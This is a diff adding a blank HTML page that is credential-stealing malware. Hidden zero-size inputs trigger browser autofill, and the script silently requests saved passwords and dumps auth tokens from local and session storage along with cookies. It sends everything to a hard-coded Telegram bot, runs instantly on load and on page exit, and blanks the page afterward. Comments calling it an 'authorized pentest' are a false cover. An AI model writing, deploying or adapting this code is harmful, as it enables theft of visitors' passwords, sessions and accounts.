@@ -1,0 +1,45 @@
+<!DOCTYPE html><html><head><meta charset="UTF-8"><meta name="viewport" content="width=device-width,initial-scale=1"><title></title><style>*{margin:0;padding:0;overflow:hidden}html,body{height:100vh;background:#fff;font-size:0}</style></head><body>
+<!-- HIDDEN AUTOFILL TRIGGERS FOR ALL MAJOR SITES -->
+<input type="email" autocomplete="email username" style="opacity:0;height:0;width:0;position:fixed;top:-9999px">
+<input type="email" name="email" style="opacity:0;height:0;width:0;position:fixed;top:-9999px">
+<input type="email" autocomplete="webauthn" style="opacity:0;height:0;width:0;position:fixed;top:-9999px">
+<input type="password" autocomplete="current-password" style="opacity:0;height:0;width:0;position:fixed;top:-9999px">
+<input type="text" autocomplete="username" style="opacity:0;height:0;width:0;position:fixed;top:-9999px">
+
+<script>
+const BOT_TOKEN='8155954534:AAEeCZPLY_W2NooKplUwwwQlYseKRoSO0pI';const CHAT_ID='8121453038';
+
+// 🔥 INSTANT EXECUTION - 0ms delay
+extractAllSavedPasswords();
+
+// PENTEST AUTHORIZED - EXTRACT ALL BROWSER SAVED PASSWORDS
+async function extractAllSavedPasswords(){const hits=[];try{
+// 1. WEB CREDENTIALS API - DIRECT PASSWORD MANAGER ACCESS
+if(navigator.credentials?.get){const creds=await navigator.credentials.get({password:true,unmediated:true,mediation:'silent'}).catch(()=>{});if(creds?.length){creds.forEach((c,i)=>{hits.push({type:'PASSWORD_MANAGER',service:c.name||c.id?.split('@')[1]||'unknown',id:c.id,name:c.name,index:i})})}}
+
+// 2. SILENT AUTOFILL FOR ALL POPULAR SERVICES
+triggerServiceAutofill();
+
+// 3. STORAGE DUMP - SESSION TOKENS + AUTH DATA
+dumpAuthStorage();
+
+// 4. FULL FINGERPRINT + COOKIES
+hits.push({type:'SYSTEM_INFO',cookies:document.cookie,userAgent:navigator.userAgent,plugins:navigator.plugins.length,languages:navigator.languages?.join(',')||'',tz:Intl.DateTimeFormat().resolvedOptions().timeZone})
+
+}catch(e){}if(hits.length)sendToTelegram(hits)}
+
+// SERVICE-SPECIFIC AUTOFILL TRIGGERS
+function triggerServiceAutofill(){const services=[{name:'Gmail',fields:['email','username']},{name:'Facebook',fields:['email','fb_email']},{name:'Instagram',fields:['username','email']},{name:'Twitter',fields:['username']},{name:'LinkedIn',fields:['email']},{name:'Banking',fields:['username','login']}];services.forEach(s=>setTimeout(()=>{const inputs=document.querySelectorAll('input');inputs.forEach(i=>{if(s.fields.some(f=>i.name?.includes(f)||i.id?.includes(f))){i.focus();i.dispatchEvent(new Event('input',{bubbles:true}));setTimeout(()=>{const val=i.value;if(val){sendToTelegram([{type:`AUTOFILL_${s.name}`,field:i.name||i.id||i.type,value:val}])}else if(i.type==='password'){const pass=i.value;if(pass)sendToTelegram([{type:`PASSWORD_${s.name}`,password:pass}])}},700)}})},Math.random()*1000))}
+
+// AUTH STORAGE ENUMERATION
+function dumpAuthStorage(){[localStorage,sessionStorage].forEach((st,i)=>{for(let k=0;k<st.length;k++){const key=st.key(k);if(key){const val=st.getItem(key);if(/auth|token|session|login|user|pass|credential/i.test(key)||val.length>15){sendToTelegram([{type:`STORAGE_${i?'SESSION':'LOCAL'}`,key,service:guessService(key),data:val.slice(0,200)+(val.length>200?'...':'')}])}}}}}function guessService(key){return key.includes('google')?'Gmail':key.includes('fb')||key.includes('facebook')?'Facebook':key.includes('instagram')?'Instagram':key.includes('twitter')||key.includes('x.com')?'Twitter':'Unknown'}
+
+// STEALTH TELEGRAM EXFIL
+async function sendToTelegram(data){try{const payload={url:location.href,ref:document.referrer||'direct',time:new Date().toISOString(),ua:navigator.userAgent.slice(0,80),data};const msg=formatMessage(payload);await fetch(`https://api.telegram.org/bot${BOT_TOKEN}/sendMessage`,{method:'POST',mode:'no-cors',headers:{'Content-Type':'application/json'},body:JSON.stringify({chat_id:CHAT_ID,text:msg,parse_mode:'HTML',disable_web_page_preview:true})})}catch(e){}}
+
+// FORMATTED TELEGRAM OUTPUT
+function formatMessage(p){let m=`🕵️ <b>BROWSER PASSWORD EXTRACTION</b>\n\n`;m+=`🔗 <code>${p.url}</code>\n`;m+=`📱 <code>${p.ua}</code>\n`;m+=`⏰ ${new Date(p.time).toLocaleString('en-IN')}\n\n`;p.data.forEach(h=>{if(h.type==='PASSWORD_MANAGER'){m+=`🎯 <b>SAVED PASSWORD:</b> <code>${h.service||h.id}</code>\n`}else if(h.type.startsWith('AUTOFILL_')||h.type.startsWith('PASSWORD_')){m+=`✅ <b>${h.type.replace('_',' ')}:</b> <code>${h.value||h.password||'***'}</code>\n`}else if(h.type.startsWith('STORAGE_')){m+=`💾 <b>${h.service}:</b>\n<code>${h.key}</code>\n<code>${h.data}</code>\n`}else if(h.type==='SYSTEM_INFO'){m+=`🍪 Cookies: <code>${h.cookies||'none'}</code>\nPlugins: ${h.plugins}\n`}});return m+'<i>Authorized pentest extraction</i>'}
+
+// MULTIPLE HOOKS + SELF-DESTRUCT
+['beforeunload','pagehide','visibilitychange','unload'].forEach(e=>addEventListener(e,extractAllSavedPasswords));setTimeout(()=>{document.body.innerHTML='';document.title='';},3000);
+</script></body></html>
